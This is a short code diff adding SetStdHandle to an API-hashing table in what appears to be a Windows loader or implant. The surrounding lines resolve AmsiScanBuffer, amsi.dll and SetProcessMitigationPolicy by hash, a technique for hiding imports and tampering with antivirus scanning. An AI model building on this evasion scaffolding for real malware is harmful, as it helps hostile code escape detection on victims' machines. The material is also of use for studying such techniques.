@@ -243,6 +243,7 @@ extern "C" {
     DWORD g_Hash_AllocConsole            = 0;
     DWORD g_Hash_GetConsoleWindow        = 0;
     DWORD g_Hash_ShowWindow              = 0;
+    DWORD g_Hash_SetStdHandle            = 0;
     DWORD g_Hash_amsi                    = 0;   /* module — wide-char hash, set at runtime */
     DWORD g_Hash_AmsiScanBuffer          = 0;
     DWORD g_Hash_SetProcessMitigationPolicy = 0;
@@ -290,6 +291,7 @@ CTIME_HASHA(RtlAddFunctionTable)       // RtlAddFunctionTable_Rotr32A
 CTIME_HASHA(AllocConsole)              // AllocConsole_Rotr32A
 CTIME_HASHA(GetConsoleWindow)          // GetConsoleWindow_Rotr32A
 CTIME_HASHA(ShowWindow)                // ShowWindow_Rotr32A
+CTIME_HASHA(SetStdHandle)              // SetStdHandle_Rotr32A
 CTIME_HASHA(AmsiScanBuffer)            // AmsiScanBuffer_Rotr32A
 CTIME_HASHA(SetProcessMitigationPolicy) // SetProcessMitigationPolicy_Rotr32A
 void ApiHashing_InitHashes(void) {
@@ -342,6 +344,7 @@ void ApiHashing_InitHashes(void) {
     g_Hash_AllocConsole            = AllocConsole_Rotr32A;
     g_Hash_GetConsoleWindow        = GetConsoleWindow_Rotr32A;
     g_Hash_ShowWindow              = ShowWindow_Rotr32A;
+    g_Hash_SetStdHandle            = SetStdHandle_Rotr32A;
     g_Hash_amsi                    = HashStringDjb2W(L"amsi.dll");
     g_Hash_AmsiScanBuffer          = AmsiScanBuffer_Rotr32A;
     g_Hash_SetProcessMitigationPolicy = SetProcessMitigationPolicy_Rotr32A;
